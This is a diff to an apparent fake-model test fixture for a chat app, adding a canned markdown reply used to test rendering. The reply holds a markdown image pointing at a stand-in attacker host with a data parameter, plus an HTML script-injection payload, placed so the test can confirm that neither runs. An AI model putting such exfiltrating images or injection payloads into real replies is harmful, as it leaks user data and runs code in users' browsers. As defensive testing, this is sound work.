@@ -90,6 +90,17 @@ ALOUD_REPLY = "Call Sita first. Then the dentist at eleven; that is all."
 IN_THE_CLOUD = "Say it in your own voice"
 CLOUD_NAME = "Maya"
 CLOUD_REPLY = "Ask Maya first. Then rest."
+# A chat message containing FORMATTED gets a reply in markdown (report 44): a heading, a list
+# with bold, a table, a link, a picture that must never load and HTML that must stay text.
+FORMATTED = "Lay it out for me"
+FORMATTED_REPLY = (
+    "## Today\n\n"
+    "1. **Bank** before 10\n"
+    "2. Call *Sita didi* about the **दस बजे** meeting\n\n"
+    "| Item | Rs |\n|:--|--:|\n| Rice | 120 |\n| Dal | 80 |\n\n"
+    "See [the menu](https://example.com/menu) and ![receipt](https://evil.example/p?d=1).\n\n"
+    "<img src=x onerror=alert(1)>"
+)
 # Seconds the fake model takes over every answer (`--thinks`): for the load run, where a model
 # that answers at once hides what many turns waiting at the same time cost.
 _model = {"thinks": 0.0}
@@ -171,6 +182,8 @@ def answer(messages: list[ModelMessage], info: AgentInfo) -> dict[str, Any]:
             return {"reply": ALOUD_REPLY}
         if IN_THE_CLOUD in said:
             return {"reply": CLOUD_REPLY}
+        if FORMATTED in said:
+            return {"reply": FORMATTED_REPLY}
         if BUSY in said:
             if DBOS.workflow_id is None:
                 raise ModelHTTPError(429, "fake", "every key is resting")
